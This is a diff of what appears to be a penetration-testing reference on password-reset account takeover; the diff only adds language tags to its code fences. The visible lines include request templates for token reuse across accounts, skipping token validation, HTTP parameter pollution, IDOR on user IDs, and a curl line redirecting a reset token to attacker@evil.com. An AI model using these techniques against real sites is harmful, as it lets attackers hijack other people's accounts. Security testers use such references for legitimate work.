@@ -73,7 +73,7 @@ loginId=victim_user&email=victim@example.com&securityAnswer1=answer1&securityAns
 
 **Testing:**
 
-```
+```text
 # 1. Map full reset flow — record every param at every step
 # 2. Check if user identifiers appear in later-step requests
 # 3. Test if swapping identifiers after verification targets different account
@@ -87,7 +87,7 @@ loginId=victim_user&email=victim@example.com&securityAnswer1=answer1&securityAns
 Two-request flow where step 1 verifies token and step 2 performs change as
 separate request requiring only `email` + "reset pending" state.
 
-```
+```text
 1. GET  /verify/<UNIQUE-HASH>   → marks email "reset pending"
 2. POST /change-password         → accepts email + new password; checks only pending state
 ```
@@ -117,7 +117,7 @@ Content-Type: application/json
 `resetToken` validated only when present. Omitting skips validation. Combined
 with sequential user ID → unauthenticated mass ATO.
 
-```
+```http
 PATCH /api/members/{numeric_id}/profile
 ```
 
@@ -166,7 +166,7 @@ session's account.
 
 **Cross-account reuse variant:**
 
-```
+```text
 # Request reset for victim@example.com → capture T_victim
 # Initiate reset for attacker@example.com → intercept change request
 # Substitute T_victim for attacker's token → server resets victim's password
@@ -176,13 +176,13 @@ session's account.
 
 ### Variant 6: Token Non-Expiry + Email Parameter in Reset URL
 
-```
+```text
 https://target.example.com/resetpsswd/email=victim@example.com&token=aknajdnskvbskfv34tr34nj3rrff33grjqw
 ```
 
 **Attack flow:**
 
-```
+```text
 # Modify email parameter to attacker-controlled address
 https://target.example.com/resetpsswd/email=attacker@evil.com&token=aknajdnskvbskfv34tr34nj3rrff33grjqw
 
@@ -202,7 +202,7 @@ curl -v "https://target.example.com/resetpsswd/email=attacker@evil.com&token=VAL
 
 **HTTP Parameter Pollution:**
 
-```
+```http
 POST /resetpsswd HTTP/1.1
 Host: target.example.com
 
@@ -269,7 +269,7 @@ Reset URL contains numeric user ID:
 `https://target.com/reset-password/0-57-<token>`. Intercept POST, change `id=57`
 to victim's ID. Server changes victim's password using attacker's token.
 
-```
+```http
 POST /api/reset-password
 {"email": "attacker@example.com", "user_id": 1}
 # If server sends reset to user 1 instead of attacker → IDOR
